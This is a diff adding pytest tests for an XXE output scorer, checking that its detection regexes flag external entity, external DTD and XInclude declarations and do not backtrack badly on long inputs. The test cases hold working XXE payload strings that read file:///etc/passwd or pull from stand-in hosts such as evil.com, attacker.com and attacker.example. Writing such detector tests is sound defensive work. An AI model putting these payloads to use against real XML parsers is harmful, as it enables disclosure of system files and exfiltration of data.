@@ -150,3 +150,80 @@ async def test_xxe_scorer_custom_pattern_under_default_name_uses_regex(patch_cen
     scorer = XXEOutputScorer(patterns={_DOCTYPE_SUBSET: r"<!DOCTYPE"})
     score = (await scorer.score_text_async("<!DOCTYPE html>"))[0]
     assert score.get_value() is True
+
+
+_EXTERNAL_ENTITY = "External Entity Declaration"
+_EXTERNAL_DTD = "External DTD Declaration"
+_XINCLUDE = "XInclude External Resource"
+
+
+@pytest.mark.timeout(10)
+@pytest.mark.parametrize(
+    ("name", "text", "expected"),
+    [
+        # Repeated openers with no closing ">" used to make the default regexes backtrack in quadratic time.
+        (_EXTERNAL_ENTITY, "<!ENTITY x SYSTEM " * 100_000, False),
+        (_EXTERNAL_ENTITY, "<!ENTITY x SYSTEM " * 20_000 + '<!ENTITY y SYSTEM "file:///etc/passwd">', True),
+        (_EXTERNAL_DTD, "<!DOCTYPE x SYSTEM " * 100_000, False),
+        (_EXTERNAL_DTD, "<!DOCTYPE x SYSTEM " * 20_000 + '<!DOCTYPE y SYSTEM "file:///etc/passwd">', True),
+        (_XINCLUDE, "<xi:include " * 100_000, False),
+        (_XINCLUDE, "<xi:include " * 20_000 + '<xi:include href="file:///etc/passwd" />', True),
+        # A closing ">" alone still made every opener rescan the suffix before the region skip.
+        (_XINCLUDE, "<xi:include " * 100_000 + ">", False),
+        (_XINCLUDE, "<include " * 100_000 + " href='file:///etc/passwd'>", False),
+    ],
+    ids=[
+        "repeated-entity",
+        "repeated-entity-then-payload",
+        "repeated-dtd",
+        "repeated-dtd-then-payload",
+        "repeated-xinclude",
+        "repeated-xinclude-then-payload",
+        "closed-xinclude",
+        "closed-include-href-without-namespace",
+    ],
+)
+async def test_xxe_scorer_scales_on_external_declarations(name: str, text: str, expected: bool, patch_central_database):
+    scorer = XXEOutputScorer(patterns={name: XXEOutputScorer._DEFAULT_PATTERNS[name]})
+    score = (await scorer.score_text_async(text))[0]
+    assert score.get_value() is expected
+
+
+@pytest.mark.parametrize(
+    ("name", "text", "expected"),
+    [
+        (_EXTERNAL_ENTITY, '<!ENTITY xxe SYSTEM "file:///etc/passwd">', True),
+        (_EXTERNAL_ENTITY, "<!ENTITY xxe SYSTEM 'netdoc:///etc/passwd'>", True),
+        (_EXTERNAL_ENTITY, '<!ENTITY xxe PUBLIC "-//A//B//EN" "http://evil.com/x.dtd">', True),
+        (_EXTERNAL_ENTITY, '<!ENTITY xxe SYSTEM "relative.dtd">', False),
+        (_EXTERNAL_ENTITY, "<!ENTITY xxe SYSTEM>", False),
+        # The opener's \S+ may cross a ">", so the quote after the crossed name still counts.
+        (_EXTERNAL_ENTITY, '<!ENTITY a>b SYSTEM "file:///etc/passwd">', True),
+        # Overlapping openers: the regex retries the inner declaration a failed outer match swallowed.
+        (_EXTERNAL_ENTITY, '<!ENTITY a<!ENTITY SYSTEM>x PUBLIC "file:///etc/passwd">', True),
+        (_EXTERNAL_DTD, '<!DOCTYPE a<!DOCTYPE SYSTEM>x PUBLIC "file:///etc/passwd">', True),
+        (_EXTERNAL_DTD, '<!DOCTYPE foo SYSTEM "file:///etc/passwd">', True),
+        (_EXTERNAL_DTD, '<!DOCTYPE doc PUBLIC "-//Attacker//DTD//EN" "http://attacker.com/evil.dtd">', True),
+        (_EXTERNAL_DTD, '<!DOCTYPE foo SYSTEM "notes.dtd">', False),
+        (_XINCLUDE, '<xi:include href="file:///etc/passwd" />', True),
+        (_XINCLUDE, '<xi:include href="https://attacker.example/collect" />', True),
+        (_XINCLUDE, '<include xmlns="http://www.w3.org/2001/XInclude" href="file:///etc/passwd" />', True),
+        (_XINCLUDE, "<include href='FTP://attacker.example/data'\nxmlns='http://www.w3.org/2001/XInclude' />", True),
+        (_XINCLUDE, "<xi:include\nparse='text' href = 'http://attacker.example/data' />", True),
+        (_XINCLUDE, '<xi:include href="relative-notes.xml" />', False),
+        (_XINCLUDE, '<document href="file:///etc/passwd" />', False),
+        (_XINCLUDE, '<include href="https://example.com/help.xml" />', False),
+        (_XINCLUDE, '<include xmlns="https://example.com/schema" href="https://example.com/help.xml" />', False),
+        (_XINCLUDE, '<xi:include data-href="https://example.com/help.xml" />', False),
+        (_XINCLUDE, '<xi:include href="file:///etc/passwd"', False),
+        (_XINCLUDE, '<include xmlns="http://www.w3.org/2001/XInclude" href="file:///etc/passwd"', False),
+    ],
+)
+async def test_xxe_scorer_declaration_verdict_matches_default_pattern(
+    name: str, text: str, expected: bool, patch_central_database
+):
+    pattern = XXEOutputScorer._DEFAULT_PATTERNS[name]
+    assert (re.search(pattern, text) is not None) is expected
+    scorer = XXEOutputScorer(patterns={name: pattern})
+    score = (await scorer.score_text_async(text))[0]
+    assert score.get_value() is expected
